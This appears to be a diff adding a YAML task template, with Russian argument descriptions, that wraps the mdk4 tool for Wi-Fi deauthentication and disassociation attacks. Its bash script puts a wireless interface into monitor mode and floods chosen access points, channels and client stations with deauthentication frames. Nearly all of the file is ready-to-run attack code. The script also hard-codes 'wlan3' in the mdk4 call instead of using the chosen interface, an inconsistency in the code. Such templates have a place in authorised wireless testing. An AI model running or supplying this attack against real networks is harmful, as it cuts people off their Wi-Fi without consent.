@@ -1,0 +1,60 @@
+description: |-
+  Запускает mdk4 в режиме Deauthentication and Disassociation
+author: vinzekatze
+
+arguments:
+  i:
+    description: имя интерфейса
+    metavar: INTERFACE
+    replacer: '#interface#'
+  b:
+    description: BSSID точек доступа / MAC адресов устройств для атаки (может принимать файлы со списками)
+    multiple: true
+    regex: '^([0-9A-Fa-f]{2}[:-]){5}([0-9A-Fa-f]{2})$|^[0-9A-Fa-f]{12}$'
+    metavar: BSSID
+    replacer: '#bssid#'
+  c:
+    description: >-
+      каналы атакуемых точек доступа (может принимать файлы со списками)
+    metavar: CHANNEL
+    multiple: true
+    replacer: '#channel#'
+    regex: '\d'
+  s:
+    metavar: MAC
+    description: атаковать конкретного клиента (станцию)
+    default: 
+      -
+    replacer: '#station#'
+    regex: '^([0-9A-Fa-f]{2}[:-]){5}([0-9A-Fa-f]{2})$|^[0-9A-Fa-f]{12}$'
+  brdk:
+    description: использовать широковещательные запросы
+    default:
+      - '-x'
+      -
+    replacer: '#brdk#'
+
+shell: bash
+mode:
+  readfile:
+    - b
+    - c
+  format:
+    b: '{!r}'
+    i: '{!r}'
+    c: '{!r}'
+    s: '-S {!r}'
+  join:
+    b: ' '
+    c: ','
+
+script: |-
+  interface=#interface#;
+  iw dev $interface info 2>&1 1>/dev/null || { echo "Device $interface not found"; exit ; };
+  sudo nmcli dev set $interface managed no; sleep 1;
+  sudo ip link set $interface down;
+  sudo iw $interface set monitor control;
+  sudo ip link set $interface up;
+  echo #bssid# > ./temp.targets-deauth.txt;
+  sudo mdk4 wlan3 d #brdk# -b ./temp.targets-deauth.txt -c #channel# #station#;
+  rm ./temp.targets-deauth.txt
